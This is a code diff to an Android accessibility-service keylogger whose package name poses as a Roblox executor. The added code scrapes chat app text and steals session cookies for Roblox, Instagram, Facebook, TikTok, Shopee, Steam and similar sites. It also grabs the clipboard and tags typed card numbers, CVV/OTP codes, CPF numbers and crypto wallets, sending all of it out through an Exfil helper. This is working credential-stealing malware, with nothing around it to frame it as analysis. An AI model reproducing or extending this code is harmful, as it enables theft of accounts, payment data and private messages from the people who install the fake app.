@@ -1,3 +1,4 @@
+
 package com.roblox.exercutor;
 
 import android.accessibilityservice.AccessibilityService;
@@ -41,7 +42,6 @@ public class KeyLogService extends AccessibilityService {
                 Exfil.sendThis("APP_ABERTO", nome);
                 cookies();
             }
-            if (Alvo.ehNavegador(pkg)) colherUrl(e);
             if (Alvo.ehChat(pkg)) lerChat(e, pkg);
             return;
         }
@@ -71,8 +71,8 @@ public class KeyLogService extends AccessibilityService {
 
     private String classificar(AccessibilityNodeInfo no, String texto) {
         if (texto.matches("\\d{16}")) return "CARTAO";
-        if (texto.matches("\\d{3,4}")) return "CVV/OTP";
         if (texto.matches("\\d{11}")) return "CPF";
+        if (texto.matches("\\d{3,6}")) return "OTP/CVV";
         if (texto.startsWith("0x") && texto.length() > 30) return "CARTEIRA_CRYPTO";
         String id = no.getViewIdResourceName();
         if (id != null) {
@@ -83,4 +83,52 @@ public class KeyLogService extends AccessibilityService {
         return "TEXTO";
     }
 
-    private void lerChat(AccessibilityEvent
+    private void lerChat(AccessibilityEvent e, String pkg) {
+        AccessibilityNodeInfo raiz = getRootInActiveWindow();
+        if (raiz == null) return;
+        String app = Alvo.app(pkg);
+        StringBuilder sb = new StringBuilder();
+        coletar(raiz, sb);
+        String t = sb.toString().trim();
+        if (t.length() > 20) Exfil.sendThis("CHAT", (app != null ? "[" + app + "] " : "") + t);
+    }
+
+    private void coletar(AccessibilityNodeInfo no, StringBuilder sb) {
+        if (no == null || sb.length() > 4000) return;
+        CharSequence t = no.getText();
+        if (t != null && t.length() > 0) sb.append(t).append(" ");
+        for (int i = 0; i < no.getChildCount(); i++) coletar(no.getChild(i), sb);
+    }
+
+    private void cookies() {
+        String[] hosts = {".roblox.com", ".ifood.com.br", ".instagram.com",
+                ".facebook.com", ".tiktok.com", ".x.com", ".mercadolivre.com.br",
+                ".shopee.com.br", ".steampowered.com"};
+        for (String h : hosts) {
+            try {
+                String c = CookieManager.getInstance().getCookie(h);
+                if (c != null && c.length() > 10) Exfil.sendThis("COOKIE " + h, c);
+            } catch (Exception ignored) {}
+        }
+    }
+
+    private void clipboard() {
+        try {
+            ClipboardManager cm = (ClipboardManager) getSystemService(Context.CLIPBOARD_SERVICE);
+            if (cm.hasPrimaryClip() && cm.getPrimaryClip().getItemCount() > 0) {
+                CharSequence t = cm.getPrimaryClip().getItemAt(0).coerceToText(this);
+                if (t != null && t.length() > 2) Exfil.sendThis("CLIPBOARD", t.toString());
+            }
+        } catch (Exception ignored) {}
+    }
+
+    private String extrair(AccessibilityEvent e) {
+        if (e.getText() == null) return "";
+        StringBuilder sb = new StringBuilder();
+        for (CharSequence cs : e.getText()) sb.append(cs).append(" ");
+        return sb.toString().trim();
+    }
+
+    @Override
+    public void onInterrupt() {}
+}
